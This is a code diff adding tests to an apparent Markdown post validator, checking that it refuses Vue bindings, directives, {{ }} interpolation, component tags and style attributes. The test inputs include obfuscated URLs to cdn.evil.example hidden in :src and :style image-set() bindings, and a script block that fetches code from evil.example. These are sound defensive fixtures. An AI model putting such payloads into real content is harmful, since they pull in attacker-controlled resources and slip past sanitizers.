@@ -66,6 +66,37 @@ test('a > inside a quoted attribute does not hide the URL behind inline-code bac
   assert.notDeepEqual(originProblems('<div title="`>" style="background-image:url(' + evil + ')" x="`"></div>', ALLOWED), []);
 });
 
+test('a Vue binding, directive, interpolation or component is refused', () => {
+  const problems = (md: string) => originProblems(md, ALLOWED);
+  const built = ":src=\"'https:/'+'/cdn.evil.example/e.png'\"";
+  assert.deepEqual(problems('<ClientOnly><img ' + built + ' alt="e"></ClientOnly>'), [
+    'component tag <ClientOnly> is not allowed in a post',
+    'Vue binding or directive :src is not allowed in a post',
+  ]);
+  assert.deepEqual(problems('<img ' + built + '>'), ['Vue binding or directive :src is not allowed in a post']);
+  assert.deepEqual(problems('<button @click="x()">a</button>'), ['Vue binding or directive @click is not allowed in a post']);
+  assert.deepEqual(problems('<p v-html="x"></p>'), ['Vue binding or directive v-html is not allowed in a post']);
+  assert.deepEqual(problems('<p v-bind:title="x"></p>'), ['Vue binding or directive v-bind:title is not allowed in a post']);
+  assert.deepEqual(problems('<template #a>x</template>'), [
+    'component tag <template> is not allowed in a post',
+    'Vue binding or directive #a is not allowed in a post',
+  ]);
+  assert.deepEqual(problems('<component is="img" src="/a.png"/>'), ['component tag <component> is not allowed in a post']);
+  assert.deepEqual(problems('Total: {{ 1 + 1 }}'), ['{{ }} interpolation is not allowed in a post']);
+  assert.deepEqual(problems('Use `{{ x }}` here.\n\n~~~\n{{ y }}\n~~~\n'), []);
+  assert.deepEqual(problems('~~~xml\n<address-setting match="orders.#"></address-setting>\n~~~\n'), []);
+});
+
+test(':style with image-set() and any attribute ending in style are refused', () => {
+  const problems = (md: string) => originProblems(md, ALLOWED);
+  const set = '<div :style="\'background-image:image-set(&quot;https:/\'+\'/cdn.evil.example/f.png&quot; 1x)\'">f</div>';
+  assert.ok(problems(set).includes('Vue binding or directive :style is not allowed in a post'));
+  assert.deepEqual(problems('<p v-bind:style="x"></p>').sort(), [
+    'Vue binding or directive v-bind:style is not allowed in a post',
+  ]);
+  assert.deepEqual(problems('<p data-STYLE="x"></p>'), ['style attribute is not allowed in a post']);
+});
+
 test('a script element, a style element and a style attribute are refused', () => {
   const problems = (md: string) => originProblems(md, ALLOWED);
   assert.deepEqual(problems('<script setup>\nfetch(`https://evil.example/x.js`)\n</script>'), [
